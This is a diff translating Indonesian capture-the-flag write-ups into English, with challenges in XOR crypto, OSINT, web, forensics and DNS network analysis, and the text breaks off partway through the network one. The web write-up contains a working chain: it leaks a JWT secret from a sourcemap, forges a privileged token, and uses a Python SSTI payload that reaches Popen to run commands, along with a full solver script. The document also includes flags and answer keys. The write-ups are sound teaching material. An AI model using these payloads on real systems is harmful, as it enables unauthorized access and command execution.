-- Panjang mask XOR adalah **16 byte** dan diulang dari indeks `0` untuk setiap transaksi tanpa salt (terbukti dari 16 byte pertama `L-001` dan `L-003` yang sama-sama bernilai `cad02fd0dbd2517592c115d1a37498fb`).
-- 16 byte pertama plaintext `L-001` adalah `LUMPIA-ORDER-V3:` (tepat 16 karakter ASCII).
+From these three files, it is clear that:
+- The XOR mask length is **16 bytes** and repeats from index `0` for every transaction without any salt (confirmed by the first 16 bytes of `L-001` and `L-003` both equaling `cad02fd0dbd2517592c115d1a37498fb`).
+- The first 16 bytes of `L-001`'s plaintext are `LUMPIA-ORDER-V3:` (exactly 16 ASCII characters).
 
-### Langkah 2: Pulihkan Mask 16-Byte & Dekripsi `L-002`
+### Step 2: Recover the 16-Byte Mask & Decrypt `L-002`
 
-Karena $\text{Ciphertext}_{L\text{-}001}[0..15] = \text{Plaintext}_{L\text{-}001}[0..15] \oplus \text{Mask}[0..15]$, maka seluruh 16 byte `Mask` diperoleh langsung dengan meng-XOR 16 byte pertama ciphertext `L-001` (`cad02fd0dbd2517592c115d1a37498fb`) dengan `LUMPIA-ORDER-V3:`:
+Since $\text{Ciphertext}_{L\text{-}001}[0..15] = \text{Plaintext}_{L\text{-}001}[0..15] \oplus \text{Mask}[0..15]$, all 16 bytes of `Mask` are obtained directly by XORing the first 16 bytes of `L-001`'s ciphertext (`cad02fd0dbd2517592c115d1a37498fb`) with `LUMPIA-ORDER-V3:`:
 
 ```bash
 $ printf "LUMPIA-ORDER-V3:" | xxd -p
 4c554d5049412d4f524445522d56333a
 ```
 
-Kita hitung nilai `Mask` 16-byte tersebut lalu gunakan untuk mendekripsi `L-002`:
+We compute the 16-byte `Mask` value and then use it to decrypt `L-002`:
 
 ```bash
 $ python3 -c "
@@ -1093,26 +1092,26 @@ CF2{crypto_lumpia_0fb3528b68ef3a1cc589}
 
 ---
 title: "Pantai Marina"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: osint
 difficulty: easy
 points: 150
-flag_format: "CF2{osint_pantai_marina_<24 karakter pertama SHA256(teks tersebut)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{osint_pantai_marina_<first 24 characters of SHA256(that text)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Pantai Marina
 
-## Ringkasan
+## Summary
 
-Dari `post.txt` dan `rules.txt`, penumpang `@dimas_senja` memiliki ID pelanggan **`PX-883`** dan naik kapal terakhir yang benar-benar berlayar (**`SAILED`**) pada `2026-10-12` sebelum laporan ditutup pukul `18:00 WIB`. Pada `trip-status.csv`, perjalanan terakhir pada `2026-10-12` yang berstatus `SAILED` adalah **`TR-702`** (`17:15 WIB`; sedangkan `TR-701` pukul `17:30` berstatus `CANCELLED` dan `TR-703` pukul `17:45` hanya `SCHEDULED`). Dari `manifest-versions.csv`, revisi terakhir untuk `TR-702` dan `PX-883` sebelum pukul `18:00 WIB` adalah tiket **`0926`** dengan status **`boarded`**. String `TR-702|0926|boarded` menghasilkan 24 karakter pertama SHA-256 `1e6a2bc634e8564f0b4f4549`.
+From `post.txt` and `rules.txt`, passenger `@dimas_senja` has customer ID **`PX-883`** and boarded the last vessel that actually sailed (**`SAILED`**) on `2026-10-12` before the report closed at `18:00 WIB`. In `trip-status.csv`, the last trip on `2026-10-12` with status `SAILED` is **`TR-702`** (`17:15 WIB`; whereas `TR-701` at `17:30` is `CANCELLED` and `TR-703` at `17:45` is only `SCHEDULED`). From `manifest-versions.csv`, the final revision for `TR-702` and `PX-883` before `18:00 WIB` is ticket **`0926`** with status **`boarded`**. The string `TR-702|0926|boarded` yields the first 24 SHA-256 characters `1e6a2bc634e8564f0b4f4549`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca `post.txt` dan `rules.txt`
+### Step 1: Read `post.txt` and `rules.txt`
 
-Kita periksa informasi akun pelanggan di `post.txt` dan ketentuan status pelayaran serta manifes di `rules.txt`:
+We inspect the customer account details in `post.txt` and the sailing status and manifest rules in `rules.txt`:
 
 ```bash
 $ cat post.txt
@@ -1122,11 +1121,11 @@ $ cat rules.txt
 Status SAILED berarti benar-benar berlayar; SCHEDULED belum menjadi bukti berlayar. Manifes append-only: untuk tiap trip+passenger, gunakan versi terakhir pada/before waktu penutupan laporan. State booked belum membuktikan boarded. Semua waktu berzona WIB.
 ```
 
-Dari sini diketahui ID penumpang adalah **`PX-883`** dan batas waktu penutupan laporan adalah **`2026-10-12T18:00:00+07:00`**.
+From this, we know the passenger ID is **`PX-883`** and the report closing cutoff is **`2026-10-12T18:00:00+07:00`**.
 
-### Langkah 2: Cari Kapal Terakhir yang Berstatus `SAILED` pada `2026-10-12`
+### Step 2: Find the Last Vessel with Status `SAILED` on `2026-10-12`
 
-Kita urutkan jadwal keberangkatan tanggal `2026-10-12` pada `trip-status.csv` dan lihat jadwal paling sore:
+We sort the departure schedule for `2026-10-12` in `trip-status.csv` and examine the latest evening trips:
 
 ```bash
 $ grep ",2026-10-12," trip-status.csv | sort -t, -k3 | tail -n 8
@@ -1140,16 +1139,16 @@ TR-701,2026-10-12,17:30,CANCELLED,2026-10-12T17:10:00+07:00
 TR-703,2026-10-12,17:45,SCHEDULED,2026-10-12T17:00:00+07:00
 ```
 
-Sesuai `rules.txt`:
-- `TR-703` (`17:45`) berstatus `SCHEDULED` (belum menjadi bukti berlayar).
-- `TR-701` (`17:30`) berstatus `CANCELLED` (dibatalkan).
-- **`TR-702`** (`17:15`) berstatus **`SAILED`** (diperbarui pada `17:20:00+07:00`, sebelum penutupan laporan `18:00:00+07:00`).
+According to `rules.txt`:
+- `TR-703` (`17:45`) is `SCHEDULED` (not proof of actual sailing).
+- `TR-701` (`17:30`) is `CANCELLED`.
+- **`TR-702`** (`17:15`) is **`SAILED`** (updated at `17:20:00+07:00`, before the `18:00:00+07:00` report cutoff).
 
-Maka perjalanan yang dimaksud adalah **`TRIP = TR-702`**.
+Therefore, the target trip is **`TRIP = TR-702`**.
 
-### Langkah 3: Cek Manifes Terakhir untuk `TR-702` dan `PX-883`
+### Step 3: Check the Latest Manifest Entry for `TR-702` and `PX-883`
 
-Kita filter `manifest-versions.csv` untuk perjalanan `TR-702` dan penumpang `PX-883`:
+We filter `manifest-versions.csv` for trip `TR-702` and passenger `PX-883`:
 
 ```bash
 $ grep "^TR-702,PX-883" manifest-versions.csv
@@ -1157,16 +1156,16 @@ TR-702,PX-883,0926,2026-10-12T17:18:00+07:00,boarded
 TR-702,PX-883,0915,2026-10-12T16:00:00+07:00,booked
 ```
 
-Versi terakhir sebelum pukul `18:00:00+07:00` adalah versi pukul `17:18:00+07:00` dengan nomor tiket **`0926`** dan status **`boarded`**.
+The latest version prior to `18:00:00+07:00` is the `17:18:00+07:00` entry with ticket number **`0926`** and status **`boarded`**.
 
-Maka jawaban kanonis dengan format `TRIP|TICKET|STATE` adalah:
+Thus, the canonical answer in `TRIP|TICKET|STATE` format is:
 ```text
 TR-702|0926|boarded
 ```
 
-### Langkah 4: Hitung Hash SHA-256 Flag
+### Step 4: Compute the Flag SHA-256 Hash
 
-Kita hitung SHA-256 dari string `TR-702|0926|boarded` tanpa newline:
+We compute the SHA-256 digest of `TR-702|0926|boarded` without a trailing newline:
 
 ```bash
 $ printf "TR-702|0926|boarded" | sha256sum
@@ -1183,47 +1182,47 @@ CF2{osint_pantai_marina_1e6a2bc634e8564f0b4f4549}
 
 ---
 title: "Pasar Johar"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: web
 difficulty: hard
 points: 500
-flag_format: "CF2{web_pasar_johar_...} (dikembalikan langsung oleh layanan)"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{web_pasar_johar_...} (returned directly by the service)"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Pasar Johar
 
-## Deskripsi Soal
+## Challenge Description
 
-> Sebuah akun pembeli mampu membuka fungsi pedagang dan mengekspor laporan internal. Temukan rangkaian kelemahan yang memungkinkan kejadian itu.
+> A buyer account was able to unlock merchant functionality and export an internal report. Identify the vulnerability chain that made this possible.
 >
-> Akses soal: `http://103.196.155.224:8103`  
-> Format jawaban: flag lengkap `CF2{...}`. Target pengujian hanya layanan soal ini.
+> Challenge access: `http://103.196.155.224:8103`  
+> Answer format: full flag `CF2{...}`. Testing scope is restricted solely to this challenge service.
 
 ---
 
-## Ringkasan Alur Penyelesaian
+## Solution Overview
 
-1. **Reconnaissance & Kebocoran Source Map (`/static/app.js.map`):** Saat memeriksa aset statis di halaman `/login`, file `/static/app.js` memuat referensi sourcemap `/static/app.js.map`. Di dalam field `sourcesContent`, tersimpan file `src/config/legacy.js` yang membocorkan konfigurasi kunci HMAC JWT masa transisi (`kid: johar-legacy-01` beserta nilai `secret`-nya) yang masih diterima oleh verifikator backend.
-2. **Eskalasi Peran via JWT `kid` Key Selection (`buyer` -> `merchant`):** Login menggunakan kredensial demo pembeli (`pembeli01` / `johar-demo`) menghasilkan JWT dengan header `kid: johar-current-01` dan klaim `"role": "buyer"`. Karena secret `johar-current-01` tidak diketahui namun backend menerima seluruh `kid` yang terdaftar di keyring internal, kami menempa token baru dengan `"role": "merchant"` dan mengubah header menjadi `"kid": "johar-legacy-01"`, lalu menandatanganinya menggunakan secret legacy yang bocor.
-3. **Server-Side Template Injection (SSTI) pada `/merchant/preview`:** Dasbor `/merchant` menampilkan informasi lokasi berkas laporan kas internal (`/srv/johar/internal/laporan-final.txt`) serta fitur pratinjau template di `/merchant/preview?template=`. Parameter `template` mengevaluasi ekspresi Python di dalam blok `{{ ... }}`. Dengan menelusuri hierarki objek Python (`''.__class__.__mro__[1].__subclasses__()`) dan memfilter class `Popen` berdasarkan nama, kami membaca isi `/srv/johar/internal/laporan-final.txt` untuk mendapatkan flag.
+1. **Reconnaissance & Source Map Leak (`/static/app.js.map`):** While inspecting static assets on the `/login` page, `/static/app.js` references the sourcemap `/static/app.js.map`. Inside its `sourcesContent` field, `src/config/legacy.js` leaks a transitional HMAC JWT key configuration (`kid: johar-legacy-01` along with its `secret`) that is still accepted by the backend verifier.
+2. **Privilege Escalation via JWT `kid` Key Selection (`buyer` -> `merchant`):** Logging in with the demo buyer credentials (`pembeli01` / `johar-demo`) returns a JWT with header `kid: johar-current-01` and claim `"role": "buyer"`. Although the secret for `johar-current-01` is unknown, the backend accepts every `kid` registered in its internal keyring. We forge a new token with `"role": "merchant"`, change the header to `"kid": "johar-legacy-01"`, and sign it using the leaked legacy secret.
+3. **Server-Side Template Injection (SSTI) on `/merchant/preview`:** The `/merchant` dashboard discloses the path to the internal cash report (`/srv/johar/internal/laporan-final.txt`) as well as a template preview feature at `/merchant/preview?template=`. The `template` parameter evaluates Python expressions inside `{{ ... }}` blocks. By traversing Python's object hierarchy (`''.__class__.__mro__[1].__subclasses__()`) and filtering for the `Popen` class by name, we read `/srv/johar/internal/laporan-final.txt` to retrieve the flag.
 
 ---
 
-## Pembahasan Langkah demi Langkah
+## Step-by-Step Walkthrough
 
-### Langkah 1: Enumerasi Awal & Menemukan Kebocoran di `/static/app.js.map`
+### Step 1: Initial Enumeration & Discovering the Leak in `/static/app.js.map`
 
-Saat pertama kali membuka layanan di `http://103.196.155.224:8103/login`, halaman menampilkan form login beserta catatan kredensial akun demo pembeli (`pembeli01` / `johar-demo`). Sebelum mencoba login, kami memeriksa source HTML dan tab Network pada Developer Tools untuk melihat aset statis yang dimuat oleh halaman.
+Opening the service at `http://103.196.155.224:8103/login` displays a login form alongside demo buyer credentials (`pembeli01` / `johar-demo`). Before logging in, we inspect the HTML source and the Network tab in Developer Tools to examine the static assets loaded by the page.
 
-Halaman memanggil skrip `/static/app.js`. Ketika isi `/static/app.js` diperiksa, bagian akhir file mencantumkan direktif sourcemap `//# sourceMappingURL=/static/app.js.map`.
+The page loads `/static/app.js`. Checking the end of `/static/app.js` reveals a sourcemap directive: `//# sourceMappingURL=/static/app.js.map`.
 
 ```bash
 curl -s http://103.196.155.224:8103/static/app.js.map | jq .
 ```
 
-Ketika `/static/app.js.map` diunduh dan dibaca, objek JSON tersebut menyimpan array `sourcesContent` dari kode sumber asli sebelum di-bundle. Pada indeks ke-1 (`src/config/legacy.js`), terdapat komentar pengembang dan konstanta kunci JWT lama:
+Downloading and parsing `/static/app.js.map` shows that the JSON object retains the `sourcesContent` array containing the original pre-bundle source files. At index 1 (`src/config/legacy.js`), there is a developer comment and legacy JWT key constants:
 
 ```javascript
 // Konfigurasi lama masa transisi (masih diterima verifikator JWT)
@@ -1233,60 +1232,60 @@ export const legacyJwt = {
 };
 ```
 
-![Langkah 1 - Inspeksi Login dan Kebocoran Source Map](screenshots/johar_step1_browser_sourcemap.png)
+![Step 1 - Login Inspection and Source Map Leak](screenshots/johar_step1_browser_sourcemap.png)
 
-Dari temuan ini kita mengantongi dua informasi penting:
-- Key ID lama: `johar-legacy-01`
+From this finding, we obtain two critical pieces of information:
+- Legacy Key ID: `johar-legacy-01`
 - HMAC Secret: `b7fb9c7257c3940afd60a8e28eaa9f2906a357571571443803977257b7acb2dd`
 
 ---
 
-### Langkah 2: Login Akun Pembeli & Eskalasi Privilege via JWT `kid`
+### Step 2: Buyer Account Login & Privilege Escalation via JWT `kid`
 
-Selanjutnya kami melakukan login ke `/login` menggunakan akun demo `pembeli01` dan password `johar-demo`:
+Next, we log in to `/login` using the demo buyer account `pembeli01` and password `johar-demo`:
 
 ```bash
 curl -s -X POST http://103.196.155.224:8103/login \
   -d "username=pembeli01&password=johar-demo"
 ```
 
-Server mengembalikan token JWT di dalam elemen `<pre>`. Setelah bagian header dan payload di-decode dari Base64URL, strukturnya terlihat seperti berikut:
+The server returns a JWT inside a `<pre>` element. After Base64URL-decoding the header and payload, its structure looks like this:
 
 - **Header:** `{"alg":"HS256","kid":"johar-current-01","typ":"JWT"}`
 - **Payload:** `{"sub":"pembeli01","role":"buyer"}`
 
-Apabila token pembeli ini langsung dipakai untuk mengakses `/merchant` dengan header `Authorization: Bearer <token>`, server menolak akses dengan `HTTP 403 Forbidden` karena endpoint tersebut mewajibkan klaim `role` bernilai `merchant`.
+If this buyer token is sent directly to `/merchant` in the `Authorization: Bearer <token>` header, the server denies access with `HTTP 403 Forbidden` because the endpoint requires the `role` claim to be `merchant`.
 
-Karena kita tidak mengetahui secret untuk `johar-current-01`, kita tidak bisa langsung memodifikasi payload pada `kid` tersebut. Namun, sesuai catatan di `legacy.js`, verifikator JWT di sisi server masih mendukung multi-key lookup berdasarkan nilai `kid` pada header token. Dengan demikian, kita dapat:
-1. Mengubah `kid` di header menjadi `johar-legacy-01`.
-2. Mengubah `role` di payload menjadi `merchant`.
-3. Menandatangani ulang token (`HMAC-SHA256`) menggunakan secret `b7fb9c7257c3940afd60a8e28eaa9f2906a357571571443803977257b7acb2dd`.
+Because we do not know the secret for `johar-current-01`, we cannot modify the payload under that `kid`. However, as noted in `legacy.js`, the server-side JWT verifier still supports multi-key lookup based on the token header's `kid` value. Therefore, we can:
+1. Change `kid` in the header to `johar-legacy-01`.
+2. Change `role` in the payload to `merchant`.
+3. Re-sign the token (`HMAC-SHA256`) using the leaked secret `b7fb9c7257c3940afd60a8e28eaa9f2906a357571571443803977257b7acb2dd`.
 
-![Langkah 2 - Dekode Token Pembeli dan Penempaan JWT Merchant](screenshots/johar_step2_terminal_jwt_forge.png)
+![Step 2 - Decoding Buyer Token and Forging Merchant JWT](screenshots/johar_step2_terminal_jwt_forge.png)
 
-Saat token hasil tempaan dikirimkan ke `GET /merchant`, server menerima tanda tangan tersebut dan membuka halaman **Dasbor Pedagang Pasar Johar**. Halaman dasbor ini mengungkap dua petunjuk krusial berikutnya:
-1. Fitur pratinjau template pedagang pada endpoint `/merchant/preview?template=...`
-2. Catatan lokasi penyimpanan laporan di server: `/srv/johar/internal/laporan-final.txt`
+When the forged token is sent to `GET /merchant`, the server accepts the signature and renders the **Dasbor Pedagang Pasar Johar** (Pasar Johar Merchant Dashboard). This dashboard exposes the next two crucial clues:
+1. A merchant template preview feature at `/merchant/preview?template=...`
+2. A note indicating the internal report path on the server: `/srv/johar/internal/laporan-final.txt`
 
 ---
 
-### Langkah 3: Eksploitasi SSTI pada `/merchant/preview` untuk Membaca Laporan Internal
+### Step 3: Exploiting SSTI on `/merchant/preview` to Read the Internal Report
 
-Tahap berikutnya adalah menguji bagaimana parameter `template` pada `/merchant/preview` diproses oleh backend.
+The next phase tests how the `template` parameter on `/merchant/preview` is evaluated by the backend.
 
-Saat kami mengirimkan input uji `{{ 7*7 }}`, server mengembalikan hasil evaluasi `49`. Namun, ketika kami mencoba tag statement Jinja2 standar seperti `{% print(7*7) %}` atau objek konteks implisit seperti `{{ self }}` / `{{ config }}`, evaluasi gagal. Hal ini menunjukkan bahwa backend menggunakan custom template evaluator yang mengeksekusi isi di dalam `{{ ... }}` sebagai ekspresi Python (`eval`), tanpa variabel global builtin langsung tetapi mengizinkan akses atribut dunder (`__class__`, `__mro__`, `__subclasses__`) pada objek literal Python.
+Sending the test input `{{ 7*7 }}` returns `49`. However, attempting standard Jinja2 statement tags such as `{% print(7*7) %}` or implicit context objects like `{{ self }}` / `{{ config }}` fails. This indicates that the backend uses a custom template evaluator that runs expressions inside `{{ ... }}` as Python `eval`, with no direct builtin globals exposed, yet permitting dunder attribute access (`__class__`, `__mro__`, `__subclasses__`) on Python literal objects.
 
-Untuk mengeksekusi perintah pembacaan berkas `/srv/johar/internal/laporan-final.txt`, kita dapat naik dari objek string literal `''` ke base class `object` (`''.__class__.__mro__[1]`), lalu mengambil daftar seluruh subclass yang dimuat di memori via `__subclasses__()`.
+To execute a command that reads `/srv/johar/internal/laporan-final.txt`, we walk up from the string literal `''` to the base `object` class (`''.__class__.__mro__[1]`), then retrieve all subclasses loaded in memory via `__subclasses__()`.
 
-Satu detail teknis yang kami temukan saat pengujian manual: urutan elemen di dalam `__subclasses__()` berubah-ubah antar-request (karena aplikasi dijalankan di balik multi-worker sehingga urutan import modul di tiap worker tidak identik). Jika kita memakai indeks statis seperti `__subclasses__()[245]`, exploit sering meleset ke class lain. Solusi paling bersih dan deterministik adalah memfilter class `subprocess.Popen` langsung menggunakan list comprehension di dalam satu ekspresi:
+One technical detail observed during manual testing: the ordering of elements inside `__subclasses__()` shifts across requests (because the application runs across multiple workers whose module import order is not identical). Relying on a static index like `__subclasses__()[245]` frequently hits the wrong class. The cleanest, deterministic approach is to filter for `subprocess.Popen` directly using a list comprehension in a single expression:
 
 ```python
 {{ [c for c in ''.__class__.__mro__[1].__subclasses__() if c.__name__=='Popen'][0](['cat','/srv/johar/internal/laporan-final.txt'],stdout=-1).communicate() }}
 ```
 
-![Langkah 3 - Eksploitasi SSTI pada Endpoint Pratinjau Merchant](screenshots/johar_step3_browser_merchant_ssti.png)
+![Step 3 - Exploiting SSTI on the Merchant Preview Endpoint](screenshots/johar_step3_browser_merchant_ssti.png)
 
-Begitu request dikirim dengan header `Authorization: Bearer <forged_jwt>`, `Popen` menjalankan `cat /srv/johar/internal/laporan-final.txt` dan mengembalikan tuple `(stdout, stderr)` yang berisi flag:
+Once the request is sent with `Authorization: Bearer <forged_jwt>`, `Popen` executes `cat /srv/johar/internal/laporan-final.txt` and returns the `(stdout, stderr)` tuple containing the flag:
 
 ```text
 (b'CF2{web_pasar_johar_4013c0f749b871c9635a}\n', b'')
@@ -1294,18 +1293,18 @@ Begitu request dikirim dengan header `Authorization: Bearer <forged_jwt>`, `Pope
 
 ---
 
-## Skrip Solver Otomatis (`solve-pasar-johar.py`)
+## Automated Solver Script (`solve-pasar-johar.py`)
 
-Seluruh rangkaian eksploitasi di atas dapat direproduksi secara otomatis dari awal hingga mendapatkan flag menggunakan pustaka standar Python:
+The entire exploit chain above can be reproduced automatically from start to flag using only the Python standard library:
 
 ```bash
 python3 -I solve-pasar-johar.py
 ```
 
 ```python
-"""Solver untuk Pasar Johar (Web Security, CF2026).
-Target: http://103.196.155.224:8103 (layanan soal resmi; satu-satunya target yang sah).
-Hanya memakai pustaka standar."""
+"""Solver for Pasar Johar (Web Security, CF2026).
+Target: http://103.196.155.224:8103 (official challenge service; sole authorized target).
+Uses only the Python standard library."""
 import base64
 import hashlib
 import hmac
@@ -1333,23 +1332,23 @@ def b64url(data: bytes) -> str:
     return base64.urlsafe_b64encode(data).decode().rstrip("=")
 
 
-# 1. Kebocoran sourcemap: /static/app.js.map menyimpan sourcesContent config/legacy.js
-#    yang mengungkap kunci JWT lama (kid: johar-legacy-01) yang masih diterima verifikator.
+# 1. Sourcemap leak: /static/app.js.map contains sourcesContent for config/legacy.js,
+#    exposing the legacy JWT key (kid: johar-legacy-01) still accepted by the verifier.
 srcmap = json.loads(get("/static/app.js.map"))
 legacy_src = srcmap["sourcesContent"][1]
 secret = re.search(r"secret:\s*(\S+)", legacy_src).group(1)
 kid = re.search(r"kid:\s*(\S+)", legacy_src).group(1)
 print("legacy kid:", kid, "secret:", secret)
 
-# 2. Login sah sebagai pembeli (kredensial demo tertulis di halaman /login) -> dapat JWT asli.
+# 2. Legitimate login as buyer (demo credentials shown on /login) -> obtain original JWT.
 login_html = post("/login", {"username": "pembeli01", "password": "johar-demo"})
 asli_token = re.search(r"<pre>(.*?)</pre>", login_html).group(1)
 h_b64, p_b64, _ = asli_token.split(".")
 payload_asli = json.loads(base64.urlsafe_b64decode(p_b64 + "=="))
 print("token asli (buyer):", payload_asli)
 
-# 3. Kebingungan kunci JWT: tempa token baru dengan role merchant, tetapi ditandatangani
-#    dengan kunci LEGACY yang bocor, bukan kunci johar-current-01 yang tidak diketahui.
+# 3. JWT key confusion: forge a new token with role merchant, but sign it
+#    using the leaked LEGACY key instead of the unknown johar-current-01 key.
 header = {"alg": "HS256", "kid": kid, "typ": "JWT"}
 payload = {"sub": payload_asli["sub"], "role": "merchant"}
 h = b64url(json.dumps(header, separators=(",", ":")).encode())
@@ -1364,10 +1363,10 @@ print(dasbor)
 
 laporan_path = re.search(r"tersimpan di:\s*(\S+)", dasbor).group(1)
 
-# 4. SSTI pada /merchant/preview?template=: mesin mengevaluasi ekspresi Python murni
-#    (bukan Jinja2 penuh -- tanpa {% %}, tanpa nama implisit, tetapi akses dunder penuh).
-#    Urutan __subclasses__() tidak stabil antar permintaan (tampaknya proses worker
-#    berbeda), jadi saring berdasarkan nama di satu ekspresi, bukan indeks posisi.
+# 4. SSTI on /merchant/preview?template=: engine evaluates pure Python expressions
+#    (not full Jinja2 -- no {% %}, no implicit globals, but full dunder access).
+#    __subclasses__() ordering is unstable across requests (likely different worker
+#    processes), so filter by class name in a single expression rather than by index.
 payload_ssti = (
     "{{ [c for c in ''.__class__.__mro__[1].__subclasses__() "
     f"if c.__name__=='Popen'][0](['cat','{laporan_path}'],stdout=-1).communicate() }}}}"
@@ -1380,9 +1379,9 @@ flag = re.search(r"CF2\{[^}]*\}", hasil).group(0)
 print("flag:", flag)
 ```
 
-![Langkah 4 - Output Eksekusi Solver Pasar Johar](screenshots/johar_step4_terminal_solver.png)
+![Step 4 - Pasar Johar Solver Execution Output](screenshots/johar_step4_terminal_solver.png)
 
-Output eksekusi:
+Execution output:
 
 ```text
 legacy kid: johar-legacy-01  secret: b7fb9c7257c3940afd60a8e28eaa9f2906a357571571443803977257b7acb2dd
@@ -1403,41 +1402,41 @@ CF2{web_pasar_johar_4013c0f749b871c9635a}
 
 ---
 title: "Sam Poo Kong"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: forensics
 difficulty: medium
 points: 250
-flag_format: "CF2{for_sam_poo_kong_...} (objek yang dipulihkan adalah flag itu sendiri)"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{for_sam_poo_kong_...} (the recovered object is the flag itself)"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Sam Poo Kong
 
-## Ringkasan
+## Summary
 
-Lima posisi fragmen objek tercampur dengan fragmen dari dua transfer lain pada kanal yang sama. Semua fragmen lolos checksum transport (CRC32), sehingga checksum bukan sinyal pembeda -- identitas objek yang benar ditentukan oleh digest SHA-256 katalog.
+Five object fragment positions were interleaved with fragments from two other transfers over the same channel. Every fragment passes its transport checksum (CRC32), so the checksum is not a distinguishing signal—the true object identity is determined by the catalogue's SHA-256 digest.
 
-## Solusi
+## Solution
 
-### Langkah 1: Kelompokkan fragmen per posisi
+### Step 1: Group Fragments by Position
 
-Setiap posisi (0-4) punya 3 kandidat dari 3 ID transfer berbeda (3^5 = 243 kombinasi total).
+Each position (0–4) has 3 candidates from 3 different transfer IDs ($3^5 = 243$ total combinations).
 
-### Langkah 2: Brute-force dicocokkan dengan compressed_sha256 katalog
+### Step 2: Brute-Force Match Against the Catalogue `compressed_sha256`
 
-Karena CRC32 transport semua valid (bukan sinyal pembeda per instruksi soal), satu-satunya cara menentukan kombinasi yang benar adalah mencocokkan SHA-256 dari fragmen tergabung dengan `compressed_sha256` pada `catalogue.json`. Tepat satu dari 243 kombinasi cocok; hasilnya didekompresi zlib langsung menjadi flag.
+Since all transport CRC32 values are valid (not a distinguishing signal per the challenge notes), the only way to identify the valid combination is to match the SHA-256 hash of the concatenated fragments against `compressed_sha256` in `catalogue.json`. Exactly one of the 243 combinations matches; decompressing the result with zlib directly yields the flag.
 
-Jalankan dari folder `writeup/` (lampiran ada di `attachments/`):
+Run from the `writeup/` directory (attachments are in `attachments/`):
 
 ```bash
 python3 -I solve-sam-poo-kong.py
 ```
 
-Skrip lengkap:
+Full script:
 
 ```python
-"""Solver untuk Sam Poo Kong (Digital Forensics, CF2026). Hanya pustaka standar."""
+"""Solver for Sam Poo Kong (Digital Forensics, CF2026). Standard library only."""
 import csv
 import hashlib
 import io
@@ -1454,9 +1453,9 @@ with tarfile.open(TAR) as t:
     catalogue = json.loads(t.extractfile("catalogue.json").read())
     rows = list(csv.DictReader(io.TextIOWrapper(t.extractfile("fragments.csv"), encoding="utf-8")))
 
-# Tiga transfer memakai kanal sama; setiap fragmen lolos checksum transport
-# meski sebagian berasal dari objek lain. CRC32 bukan sinyal pembeda -- yang
-# menentukan identitas objek adalah compressed_sha256 pada katalog.
+# Three transfers share the same channel; every fragment passes its transport checksum
+# even when some belong to other objects. CRC32 is not a distinguishing signal --
+# object identity is determined by compressed_sha256 in the catalogue.
 by_pos = defaultdict(list)
 for r in rows:
     by_pos[int(r["position"])].append(bytes.fromhex(r["hex"]))
@@ -1472,10 +1471,10 @@ for combo in product(*[by_pos[p] for p in range(n)]):
         print("objek (setelah zlib):", pesan)
         break
 else:
-    raise SystemExit("tidak ada kombinasi yang cocok dengan compressed_sha256")
+    raise SystemExit("no combination matches compressed_sha256")
 ```
 
-Hasil:
+Output:
 
 ```
 blob cocok dengan compressed_sha256 katalog, panjang: 50
@@ -1492,26 +1491,26 @@ CF2{for_sam_poo_kong_da00378693800796e12b}
 
 ---
 title: "Simpang Lima"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: network
 difficulty: easy
 points: 100
-flag_format: "CF2{simpang_lima_<24 hex pertama SHA256(pesan)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{simpang_lima_<first 24 hex chars of SHA256(message)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Simpang Lima
 
-## Ringkasan
+## Summary
 
-Rekaman paket jaringan (`simpang-lima.pcap`) hanya berisi 16 paket DNS TXT. Berdasarkan `dhcp-leases.csv` dan `incident.txt`, kita cukup mengecek alamat IP milik **`terminal-TW-204`** (`10.26.5.17`), menampilkan isi respons DNS TXT dengan `tshark`, mengambil satu-satunya sesi yang utuh (`run-7`, lengkap `1/5` sampai `5/5`), lalu mendekode potongan Base64-nya dan menghitung SHA-256 langsung dari terminal tanpa perlu membuat skrip khusus.
+The packet capture (`simpang-lima.pcap`) contains only 16 DNS TXT packets. Based on `dhcp-leases.csv` and `incident.txt`, we simply verify the IP address assigned to **`terminal-TW-204`** (`10.26.5.17`), inspect the DNS TXT responses using `tshark`, select the only complete session (`run-7`, complete from `1/5` through `5/5`), decode its Base64 chunks, and compute the SHA-256 hash directly from the terminal without needing a custom script.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca Instruksi Insiden & Tabel DHCP
+### Step 1: Read the Incident Instructions & DHCP Lease Table
 
-Kita cek isi berkas `incident.txt` dan `dhcp-leases.csv`:
+We check the contents of `incident.txt` and `dhcp-leases.csv`:
 
 ```bash
 $ cat incident.txt
@@ -1529,13 +1528,13 @@ terminal-TW-204,10.26.5.17,2026-10-11T16:00:00Z,2026-10-11T18:00:00Z
 test-laptop,10.26.5.99,2026-10-11T16:00:00Z,2026-10-11T18:00:00Z
 ```
 
-Dari sini kita tahu:
-- Host yang dicari adalah **`terminal-TW-204`** dengan IP **`10.26.5.17`** (sedangkan `10.26.5.99` milik `test-laptop` adalah pengecoh).
-- Kita hanya menerima urutan `run-ID` yang bagiannya lengkap (`1/TOTAL` s/d `TOTAL/TOTAL`).
+From this, we know:
+- The target host is **`terminal-TW-204`** with IP **`10.26.5.17`** (whereas `10.26.5.99` belongs to `test-laptop`, a decoy).
+- We only accept a `run-ID` sequence whose parts are complete (`1/TOTAL` through `TOTAL/TOTAL`).
 
-### Langkah 2: Periksa Paket DNS TXT dengan `tshark`
+### Step 2: Inspect DNS TXT Packets with `tshark`
 
-Karena ukuran `simpang-lima.pcap` sangat kecil (hanya 16 paket), kita langsung tampilkan paket respons DNS (`dns.txt`) menggunakan `tshark`:
